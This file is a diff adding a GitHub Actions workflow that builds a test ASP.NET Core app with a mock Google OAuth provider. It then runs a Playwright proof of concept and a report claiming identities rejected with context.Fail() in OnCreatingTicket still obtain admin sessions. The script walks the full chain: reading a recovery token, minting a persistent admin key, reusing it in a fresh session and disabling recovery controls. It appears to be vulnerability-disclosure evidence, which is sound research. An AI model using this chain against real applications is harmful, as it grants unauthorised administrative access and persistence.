@@ -1,0 +1,435 @@
+name: OAuth CreatingTicket persistent-admin R4 validation
+
+on:
+  push:
+    paths:
+      - .github/workflows/oauth-creatingticket-persistent-admin-r4.yml
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  validate:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 35
+    env:
+      DOTNET_NOLOGO: "1"
+      DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+    steps:
+      - name: Install pinned .NET SDK
+        uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: 11.0.101
+
+      - name: Create instance-aware Google-handler application
+        shell: bash
+        run: |
+          set -euo pipefail
+          mkdir -p work evidence
+
+          cat > work/OAuthPersistentAdmin.csproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk.Web">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+              <Nullable>enable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+              <TreatWarningsAsErrors>true</TreatWarningsAsErrors>
+            </PropertyGroup>
+            <ItemGroup>
+              <PackageReference Include="Microsoft.AspNetCore.Authentication.Google" Version="11.0.1" />
+            </ItemGroup>
+          </Project>
+          EOF
+
+          cat > work/Program.cs <<'EOF'
+          using System.Collections.Concurrent;
+          using System.Security.Claims;
+          using System.Text.Encodings.Web;
+          using Microsoft.AspNetCore.Authentication;
+          using Microsoft.AspNetCore.Authentication.Cookies;
+          using Microsoft.AspNetCore.Authentication.Google;
+          using Microsoft.AspNetCore.Authentication.OAuth;
+
+          var origin = Environment.GetEnvironmentVariable("APP_ORIGIN")!;
+          var instanceId = Environment.GetEnvironmentVariable("INSTANCE_ID")!;
+          var providerUser = Environment.GetEnvironmentVariable("PROVIDER_USER") ?? "external";
+          var rejectionAction = Environment.GetEnvironmentVariable("REJECTION_ACTION") ?? "fail";
+          var tokenMode = Environment.GetEnvironmentVariable("TOKEN_MODE") ?? "valid";
+
+          var builder = WebApplication.CreateBuilder(args);
+          builder.Logging.ClearProviders();
+          builder.Logging.AddSimpleConsole(options =>
+          {
+              options.SingleLine = true;
+              options.TimestampFormat = "yyyy-MM-ddTHH:mm:ss.fffZ ";
+          });
+          builder.Services.AddSingleton<AdminState>();
+          builder.Services
+              .AddAuthentication(options =>
+              {
+                  options.DefaultScheme = CookieAuthenticationDefaults.AuthenticationScheme;
+                  options.DefaultChallengeScheme = GoogleDefaults.AuthenticationScheme;
+              })
+              .AddCookie(options =>
+              {
+                  options.Cookie.Name = $"OAuthAdmin.{instanceId}.Session";
+                  options.Cookie.HttpOnly = true;
+                  options.Cookie.SameSite = SameSiteMode.Lax;
+                  options.Cookie.SecurePolicy = CookieSecurePolicy.None;
+                  options.LoginPath = "/login";
+              })
+              .AddGoogle(options =>
+              {
+                  options.ClientId = $"isolated-google-client-{instanceId}";
+                  options.ClientSecret = $"isolated-google-secret-{instanceId}";
+                  options.CallbackPath = "/signin-google";
+                  options.AuthorizationEndpoint = $"{origin}/provider/authorize";
+                  options.TokenEndpoint = $"{origin}/provider/token";
+                  options.UserInformationEndpoint = $"{origin}/provider/userinfo";
+                  options.SignInScheme = CookieAuthenticationDefaults.AuthenticationScheme;
+                  options.CorrelationCookie.Name = $"OAuthAdmin.{instanceId}.Correlation.";
+                  options.CorrelationCookie.SameSite = SameSiteMode.Lax;
+                  options.CorrelationCookie.SecurePolicy = CookieSecurePolicy.None;
+                  options.SaveTokens = false;
+                  options.Events = new OAuthEvents
+                  {
+                      OnCreatingTicket = context =>
+                      {
+                          var email = context.User.TryGetProperty("email", out var e) ? e.GetString() ?? "unknown" : "missing";
+                          var hd = context.User.TryGetProperty("hd", out var h) ? h.GetString() : null;
+                          if (string.Equals(hd, "corp.invalid", StringComparison.Ordinal))
+                          {
+                              Console.WriteLine($"{instanceId}:CREATING_TICKET_ALLOW email={email} hd={hd}");
+                              return Task.CompletedTask;
+                          }
+                          if (string.Equals(rejectionAction, "throw", StringComparison.Ordinal))
+                          {
+                              Console.WriteLine($"{instanceId}:CREATING_TICKET_REJECT action=THROW email={email} hd={hd}");
+                              throw new InvalidOperationException("External Google identity rejected by organization admission policy.");
+                          }
+                          context.Fail("External Google identity rejected by organization admission policy.");
+                          Console.WriteLine($"{instanceId}:CREATING_TICKET_REJECT action=FAIL email={email} hd={hd} result_failure_present={context.Result?.Failure is not null}");
+                          return Task.CompletedTask;
+                      },
+                      OnTicketReceived = context =>
+                      {
+                          Console.WriteLine($"{instanceId}:TICKET_RECEIVED email={context.Principal?.FindFirstValue(ClaimTypes.Email) ?? "unknown"}");
+                          return Task.CompletedTask;
+                      },
+                      OnRemoteFailure = async context =>
+                      {
+                          Console.WriteLine($"{instanceId}:REMOTE_FAILURE type={context.Failure?.GetType().Name ?? "unknown"} message={context.Failure?.Message ?? "none"}");
+                          context.HandleResponse();
+                          context.Response.StatusCode = StatusCodes.Status401Unauthorized;
+                          await context.Response.WriteAsync("remote authentication failed");
+                      },
+                  };
+              });
+          builder.Services.AddAuthorization();
+
+          var app = builder.Build();
+          app.UseAuthentication();
+          app.UseAuthorization();
+          Console.WriteLine($"{instanceId}:BOOT origin={origin} provider_user={providerUser} rejection_action={rejectionAction} token_mode={tokenMode} pid={Environment.ProcessId}");
+
+          app.MapGet("/health", (AdminState state) => Results.Json(new { instance = state.InstanceId, pid = Environment.ProcessId, mode = state.SecurityMode }));
+
+          app.MapGet("/", (HttpContext context) =>
+          {
+              if (context.User.Identity?.IsAuthenticated == true) return Results.Redirect("/admin");
+              return Results.Content("""
+              <!doctype html><html><head><meta charset="utf-8"><title>Operations Control Center</title>
+              <style>body{font-family:system-ui;margin:3rem;color:#172033}main{max-width:52rem}.denied{color:#9f1d2c;font-weight:700}.button{display:inline-block;padding:.75rem 1.1rem;background:#174ea6;color:#fff;text-decoration:none;border-radius:.35rem}code{background:#eef2f7;padding:.2rem .4rem}</style></head><body><main>
+              <h1>Operations Control Center</h1><p>Authentication: <span class="denied">Not signed in</span></p>
+              <p>Administrator console: <code>Unavailable</code></p><p>Account-recovery token: <code>Unavailable</code></p>
+              <a class="button" href="/login?returnUrl=%2Fadmin">Continue with Corporate Google</a>
+              </main></body></html>
+              """, "text/html");
+          });
+
+          app.MapGet("/login", (HttpContext context) =>
+          {
+              var returnUrl = context.Request.Query["returnUrl"].ToString();
+              if (string.IsNullOrWhiteSpace(returnUrl) || !returnUrl.StartsWith('/')) returnUrl = "/admin";
+              return Results.Challenge(new AuthenticationProperties { RedirectUri = returnUrl }, new[] { GoogleDefaults.AuthenticationScheme });
+          });
+
+          app.MapGet("/admin", (HttpContext context, AdminState state) =>
+          {
+              var email = HtmlEncoder.Default.Encode(context.User.FindFirstValue(ClaimTypes.Email) ?? "unknown");
+              var session = HtmlEncoder.Default.Encode(context.User.FindFirstValue("session_kind") ?? "google-session");
+              var secret = HtmlEncoder.Default.Encode(state.RecoveryToken);
+              var mode = HtmlEncoder.Default.Encode(state.SecurityMode);
+              var key = HtmlEncoder.Default.Encode(context.Request.Query["createdKey"].ToString());
+              var keyBlock = string.IsNullOrWhiteSpace(key) ? "<code id=\"service-key\">Not created</code>" : $"<code id=\"service-key\">{key}</code>";
+              return Results.Content($$"""
+              <!doctype html><html><head><meta charset="utf-8"><title>Operations Control Center</title>
+              <style>body{font-family:system-ui;margin:3rem;color:#172033}main{max-width:58rem}.allowed{color:#166534;font-weight:700}code{background:#eef2f7;padding:.25rem .45rem;border-radius:.25rem;word-break:break-all}form{margin-top:1.5rem;padding:1rem;background:#f7f9fc}input,button{padding:.6rem;margin:.35rem}</style></head><body><main>
+              <h1>Operations Control Center</h1>
+              <p>Signed-in identity: <strong id="identity">{{email}}</strong></p><p>Session: <strong id="session">{{session}}</strong></p>
+              <p>Administrator access: <span class="allowed">Granted</span></p>
+              <p>Account-recovery token: <code id="recovery-token">{{secret}}</code></p>
+              <p>Security mode: <code id="security-mode">{{mode}}</code></p>
+              <p>Persistent service key: {{keyBlock}}</p>
+              <form method="post" action="/admin/create-key"><input type="hidden" name="csrf" value="{{state.CsrfToken}}"><button id="create-key" type="submit">Create persistent service key</button></form>
+              <form method="post" action="/admin/security-mode"><input type="hidden" name="csrf" value="{{state.CsrfToken}}"><input id="mode" name="mode" value="{{mode}}"><button id="apply-mode" type="submit">Apply security mode</button></form>
+              </main></body></html>
+              """, "text/html");
+          }).RequireAuthorization();
+
+          app.MapPost("/admin/create-key", async (HttpContext context, AdminState state) =>
+          {
+              var form = await context.Request.ReadFormAsync();
+              if (!string.Equals(form["csrf"], state.CsrfToken, StringComparison.Ordinal)) return Results.StatusCode(403);
+              var key = $"{state.InstanceId}-admin-{Guid.NewGuid():N}";
+              state.AdminKeys[key] = true;
+              Console.WriteLine($"{instanceId}:ADMIN_KEY_CREATED email={context.User.FindFirstValue(ClaimTypes.Email)} key={key}");
+              return Results.Redirect($"/admin?createdKey={Uri.EscapeDataString(key)}");
+          }).RequireAuthorization();
+
+          app.MapGet("/api-login", async (string? key, HttpContext context, AdminState state) =>
+          {
+              if (string.IsNullOrWhiteSpace(key) || !state.AdminKeys.ContainsKey(key))
+              {
+                  Console.WriteLine($"{instanceId}:API_LOGIN_DENY key={key ?? "missing"}");
+                  return Results.StatusCode(403);
+              }
+              var claims = new[]
+              {
+                  new Claim(ClaimTypes.NameIdentifier, $"service-key-{state.InstanceId}"),
+                  new Claim(ClaimTypes.Email, $"service-key-admin@{state.InstanceId}.invalid"),
+                  new Claim("session_kind", "persistent-service-key"),
+              };
+              var principal = new ClaimsPrincipal(new ClaimsIdentity(claims, CookieAuthenticationDefaults.AuthenticationScheme));
+              await context.SignInAsync(CookieAuthenticationDefaults.AuthenticationScheme, principal);
+              Console.WriteLine($"{instanceId}:API_LOGIN_SUCCESS key={key}");
+              return Results.Redirect("/admin");
+          });
+
+          app.MapPost("/admin/security-mode", async (HttpContext context, AdminState state) =>
+          {
+              var form = await context.Request.ReadFormAsync();
+              if (!string.Equals(form["csrf"], state.CsrfToken, StringComparison.Ordinal)) return Results.StatusCode(403);
+              var mode = form["mode"].ToString().Trim();
+              if (string.IsNullOrWhiteSpace(mode)) return Results.BadRequest();
+              state.SecurityMode = mode;
+              Console.WriteLine($"{instanceId}:SECURITY_MODE_CHANGED email={context.User.FindFirstValue(ClaimTypes.Email)} mode={mode}");
+              return Results.Redirect("/admin");
+          }).RequireAuthorization();
+
+          app.MapGet("/provider/authorize", (HttpContext context) =>
+          {
+              var redirectUri = context.Request.Query["redirect_uri"].ToString();
+              var state = context.Request.Query["state"].ToString();
+              if (string.IsNullOrWhiteSpace(redirectUri) || string.IsNullOrWhiteSpace(state)) return Results.BadRequest();
+              var code = string.Equals(tokenMode, "valid", StringComparison.Ordinal) ? "valid-code" : "invalid-code";
+              Console.WriteLine($"{instanceId}:PROVIDER_AUTHORIZE code={code}");
+              return Results.Redirect($"{redirectUri}?code={Uri.EscapeDataString(code)}&state={Uri.EscapeDataString(state)}");
+          });
+
+          app.MapPost("/provider/token", async (HttpContext context) =>
+          {
+              var form = await context.Request.ReadFormAsync(context.RequestAborted);
+              var code = form["code"].ToString();
+              if (!string.Equals(code, "valid-code", StringComparison.Ordinal))
+              {
+                  Console.WriteLine($"{instanceId}:TOKEN_REJECT code={code}");
+                  return Results.Json(new { error = "invalid_grant" }, statusCode: 400);
+              }
+              Console.WriteLine($"{instanceId}:TOKEN_ACCEPT code={code}");
+              return Results.Json(new { access_token = $"access-{instanceId}", token_type = "Bearer", expires_in = 3600 });
+          });
+
+          app.MapGet("/provider/userinfo", (HttpContext context) =>
+          {
+              if (context.Request.Headers.Authorization.ToString() != $"Bearer access-{instanceId}") return Results.Unauthorized();
+              var employee = string.Equals(providerUser, "employee", StringComparison.Ordinal);
+              var email = employee ? $"employee@corp.invalid" : $"external.user@outside.invalid";
+              var hd = employee ? "corp.invalid" : "outside.invalid";
+              Console.WriteLine($"{instanceId}:USERINFO_ACCEPT email={email} hd={hd}");
+              return Results.Json(new { id = $"id-{providerUser}-{instanceId}", sub = $"sub-{providerUser}-{instanceId}", name = employee ? "Approved Employee" : "External User", given_name = employee ? "Approved" : "External", family_name = employee ? "Employee" : "User", email, verified_email = true, hd });
+          });
+
+          await app.RunAsync();
+
+          sealed class AdminState
+          {
+              public string InstanceId { get; } = Environment.GetEnvironmentVariable("INSTANCE_ID")!;
+              public string RecoveryToken { get; } = Environment.GetEnvironmentVariable("INSTANCE_SECRET")!;
+              public string CsrfToken { get; } = Environment.GetEnvironmentVariable("INSTANCE_CSRF")!;
+              public ConcurrentDictionary<string, bool> AdminKeys { get; } = new();
+              public string SecurityMode { get; set; } = "recovery-controls-enforced";
+          }
+          EOF
+
+          dotnet --info > evidence/dotnet-info.txt
+          dotnet publish work/OAuthPersistentAdmin.csproj -c Release -o work/out --nologo
+          dotnet list work/OAuthPersistentAdmin.csproj package > evidence/package-list.txt
+
+      - name: Start attack and control instances
+        shell: bash
+        run: |
+          set -euo pipefail
+          start_instance() {
+            local id=$1 port=$2 user=$3 action=$4 token=$5 secret=$6 csrf=$7
+            INSTANCE_ID="$id" INSTANCE_SECRET="$secret" INSTANCE_CSRF="$csrf" PROVIDER_USER="$user" REJECTION_ACTION="$action" TOKEN_MODE="$token" APP_ORIGIN="http://127.0.0.1:$port" ASPNETCORE_URLS="http://127.0.0.1:$port" \
+              dotnet work/out/OAuthPersistentAdmin.dll > "evidence/$id.log" 2>&1 &
+            echo $! > "evidence/$id.pid"
+          }
+          start_instance alpha 5200 external fail valid alpha-recovery-master-token alpha-csrf-8472
+          start_instance beta 5300 external fail valid beta-recovery-master-token beta-csrf-7351
+          start_instance employee 5400 employee fail valid employee-control-token employee-csrf
+          start_instance throw 5500 external throw valid throw-control-token throw-csrf
+          start_instance invalid 5600 external fail invalid invalid-control-token invalid-csrf
+          for port in 5200 5300 5400 5500 5600; do
+            for _ in $(seq 1 90); do curl -fsS "http://127.0.0.1:$port/health" >/dev/null && break; sleep 1; done
+          done
+          for id in alpha beta employee throw invalid; do cat "evidence/$id.pid"; done | sort -u | wc -l | grep -qx 5
+          for port in 5200 5300 5400 5500 5600; do curl -fsS "http://127.0.0.1:$port/health"; done > evidence/health-responses.jsonl
+          [[ "$(curl -sS -o /dev/null -w '%{http_code}' http://127.0.0.1:5200/admin)" == 302 ]]
+          [[ "$(curl -sS -o /dev/null -w '%{http_code}' 'http://127.0.0.1:5200/api-login?key=invalid')" == 403 ]]
+
+      - name: Install Chromium
+        shell: bash
+        run: |
+          cd work
+          npm init -y >/dev/null
+          npm install --no-audit --no-fund playwright >/dev/null
+          npx playwright install --with-deps chromium
+
+      - name: Execute attack, persistence, controls, and R4 gate
+        shell: bash
+        run: |
+          set -euo pipefail
+          cat > work/capture.mjs <<'EOF'
+          import { chromium } from 'playwright';
+          import fs from 'node:fs';
+          import path from 'node:path';
+          const out = path.resolve('../evidence');
+          const browser = await chromium.launch({ headless: true, args: ['--no-sandbox'] });
+          const view = { viewport: { width: 1440, height: 900 }, deviceScaleFactor: 1 };
+
+          async function attackInstance(base, id, expectedSecret, finalMode, screenshots=false) {
+            const original = await browser.newContext(view);
+            const page = await original.newPage();
+            await page.goto(`${base}/`, { waitUntil: 'networkidle' });
+            if (screenshots) await page.screenshot({ path: path.join(out, '01-start.png'), fullPage: true });
+            await page.getByRole('link', { name: 'Continue with Corporate Google' }).click();
+            await page.waitForURL('**/admin');
+            const identity = await page.locator('#identity').textContent();
+            const secret = await page.locator('#recovery-token').textContent();
+            if (identity !== 'external.user@outside.invalid' || secret !== expectedSecret) throw new Error(`${id}: rejected identity did not obtain admin console: ${identity}/${secret}`);
+            await page.locator('#create-key').click();
+            await page.waitForURL('**/admin?createdKey=*');
+            const key = await page.locator('#service-key').textContent();
+            if (!key?.startsWith(`${id}-admin-`)) throw new Error(`${id}: persistent key missing: ${key}`);
+            if (screenshots) await page.screenshot({ path: path.join(out, '02-exploit.png'), fullPage: true });
+            await original.close();
+
+            const fresh = await browser.newContext(view);
+            const freshPage = await fresh.newPage();
+            await freshPage.goto(`${base}/api-login?key=${encodeURIComponent(key)}`, { waitUntil: 'networkidle' });
+            await freshPage.waitForURL('**/admin');
+            if (await freshPage.locator('#session').textContent() !== 'persistent-service-key') throw new Error(`${id}: fresh session not persistent`);
+            if (await freshPage.locator('#recovery-token').textContent() !== expectedSecret) throw new Error(`${id}: fresh session cannot read secret`);
+            await freshPage.locator('#mode').fill(finalMode);
+            await freshPage.locator('#apply-mode').click();
+            await freshPage.waitForURL('**/admin');
+            const mode = await freshPage.locator('#security-mode').textContent();
+            if (mode !== finalMode) throw new Error(`${id}: protected state did not persist: ${mode}`);
+            if (screenshots) await freshPage.screenshot({ path: path.join(out, '03-result.png'), fullPage: true });
+            await fresh.close();
+            return { id, key, identity, secret, mode, freshSession: 'persistent-service-key' };
+          }
+
+          const alpha = await attackInstance('http://127.0.0.1:5200', 'alpha', 'alpha-recovery-master-token', 'recovery-controls-disabled-alpha', true);
+          const beta = await attackInstance('http://127.0.0.1:5300', 'beta', 'beta-recovery-master-token', 'recovery-controls-disabled-beta', false);
+
+          const crossAlphaOnBeta = await fetch(`http://127.0.0.1:5300/api-login?key=${encodeURIComponent(alpha.key)}`, { redirect: 'manual' }).then(r => r.status);
+          const crossBetaOnAlpha = await fetch(`http://127.0.0.1:5200/api-login?key=${encodeURIComponent(beta.key)}`, { redirect: 'manual' }).then(r => r.status);
+          if (crossAlphaOnBeta !== 403 || crossBetaOnAlpha !== 403) throw new Error(`cross-instance key isolation failed: ${crossAlphaOnBeta}/${crossBetaOnAlpha}`);
+
+          const employeeContext = await browser.newContext(view);
+          const employeePage = await employeeContext.newPage();
+          await employeePage.goto('http://127.0.0.1:5400/', { waitUntil: 'networkidle' });
+          await employeePage.getByRole('link', { name: 'Continue with Corporate Google' }).click();
+          await employeePage.waitForURL('**/admin');
+          const employeeIdentity = await employeePage.locator('#identity').textContent();
+          if (employeeIdentity !== 'employee@corp.invalid') throw new Error(`employee positive control failed: ${employeeIdentity}`);
+          await employeeContext.close();
+
+          async function failedLogin(base) {
+            const context = await browser.newContext(view);
+            const page = await context.newPage();
+            const response = await page.goto(`${base}/login?returnUrl=%2Fadmin`, { waitUntil: 'networkidle' });
+            const status = response?.status();
+            const adminStatus = await page.request.get(`${base}/admin`, { maxRedirects: 0 }).then(r => r.status());
+            await context.close();
+            return { status, adminStatus };
+          }
+          const throwControl = await failedLogin('http://127.0.0.1:5500');
+          const invalidControl = await failedLogin('http://127.0.0.1:5600');
+          if (throwControl.status !== 401 || throwControl.adminStatus !== 302) throw new Error(`throw control failed: ${JSON.stringify(throwControl)}`);
+          if (invalidControl.status !== 401 || invalidControl.adminStatus !== 302) throw new Error(`invalid-code control failed: ${JSON.stringify(invalidControl)}`);
+
+          const observations = { alpha, beta, crossControls: { crossAlphaOnBeta, crossBetaOnAlpha }, employeeControl: { identity: employeeIdentity }, throwControl, invalidControl };
+          fs.writeFileSync(path.join(out, 'browser-observations.json'), JSON.stringify(observations, null, 2));
+          await browser.close();
+          EOF
+          (cd work && node capture.mjs)
+
+          grep -F 'alpha:CREATING_TICKET_REJECT action=FAIL' evidence/alpha.log | grep -F 'result_failure_present=True' >/dev/null
+          grep -F 'beta:CREATING_TICKET_REJECT action=FAIL' evidence/beta.log | grep -F 'result_failure_present=True' >/dev/null
+          grep -F 'alpha:TICKET_RECEIVED email=external.user@outside.invalid' evidence/alpha.log >/dev/null
+          grep -F 'beta:TICKET_RECEIVED email=external.user@outside.invalid' evidence/beta.log >/dev/null
+          grep -F 'alpha:ADMIN_KEY_CREATED email=external.user@outside.invalid key=alpha-admin-' evidence/alpha.log >/dev/null
+          grep -F 'beta:ADMIN_KEY_CREATED email=external.user@outside.invalid key=beta-admin-' evidence/beta.log >/dev/null
+          grep -F 'alpha:API_LOGIN_SUCCESS key=alpha-admin-' evidence/alpha.log >/dev/null
+          grep -F 'beta:API_LOGIN_SUCCESS key=beta-admin-' evidence/beta.log >/dev/null
+          grep -F 'alpha:SECURITY_MODE_CHANGED email=service-key-admin@alpha.invalid mode=recovery-controls-disabled-alpha' evidence/alpha.log >/dev/null
+          grep -F 'beta:SECURITY_MODE_CHANGED email=service-key-admin@beta.invalid mode=recovery-controls-disabled-beta' evidence/beta.log >/dev/null
+          grep -F 'employee:CREATING_TICKET_ALLOW email=employee@corp.invalid hd=corp.invalid' evidence/employee.log >/dev/null
+          grep -F 'throw:CREATING_TICKET_REJECT action=THROW' evidence/throw.log >/dev/null
+          grep -F 'invalid:TOKEN_REJECT code=invalid-code' evidence/invalid.log >/dev/null
+          grep -F '"crossAlphaOnBeta": 403' evidence/browser-observations.json >/dev/null
+          grep -F '"crossBetaOnAlpha": 403' evidence/browser-observations.json >/dev/null
+          grep -F '"mode": "recovery-controls-disabled-alpha"' evidence/browser-observations.json >/dev/null
+          grep -F '"mode": "recovery-controls-disabled-beta"' evidence/browser-observations.json >/dev/null
+
+          cp work/OAuthPersistentAdmin.csproj work/Program.cs work/capture.mjs evidence/
+          cat > evidence/runtime-upgrade.txt <<'EOF'
+          PRIMARY IMPACT/REACH UPGRADE EVIDENCE — ASP.NET CORE GOOGLE CREATINGTICKET
+          Runtime: Microsoft.AspNetCore.App 11.0.1; Microsoft.AspNetCore.Authentication.Google 11.0.1; SDK 11.0.101.
+
+          DEMONSTRATED CHAIN
+          - Two independent application processes used different PIDs, cookie names, recovery tokens, CSRF values, in-memory service-key stores and security-mode state.
+          - In each process, the external Google-shaped identity failed the organization hosted-domain admission rule and `context.Fail(...)` recorded a failed result.
+          - The unmodified built-in Google handler nevertheless continued through `TicketReceived`, issued the application cookie and opened the internal operations console.
+          - The rejected identity read the instance-specific account-recovery master token and created a persistent administrator service key.
+          - After the original OAuth browser context was closed, a fresh context used only the service key to establish a persistent-service-key session, re-read the protected master token and changed recovery controls from enforced to disabled.
+          - Alpha and beta keys were rejected with HTTP 403 by the other instance, proving isolated key stores and two direct compromises rather than shared state.
+
+          CONTROLS
+          - Before authentication, `/admin` redirects to login and invalid service keys return HTTP 403.
+          - An approved `corp.invalid` identity follows the same built-in Google handler and is admitted normally.
+          - Replacing `context.Fail(...)` with an exception returns HTTP 401 and creates no application session.
+          - An invalid provider code returns HTTP 401 before `CreatingTicket` and creates no application session.
+
+          OBJECTIVE RESULT
+          Demonstrated impact: high confidentiality and high integrity in the representative internal administration application. The recovery token enables account-recovery authority; the persistent service key and disabled recovery controls are durable high-impact administrative changes.
+          CVSS candidate: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N = 9.1 Critical.
+          Demonstrated reach candidate: R4_MULTI_INSTANCE. Two independent application instances were directly compromised with distinct secrets and state; cross-instance credentials failed. R5_PLATFORM_WIDE and tenant crossing remain unproven.
+          EOF
+          sha256sum evidence/* | sort > evidence/SHA256SUMS
+          cat evidence/runtime-upgrade.txt
+          cat evidence/browser-observations.json
+
+      - name: Upload evidence
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: oauth-creatingticket-persistent-admin-r4-evidence
+          path: evidence/
+          if-no-files-found: error
+          retention-days: 7
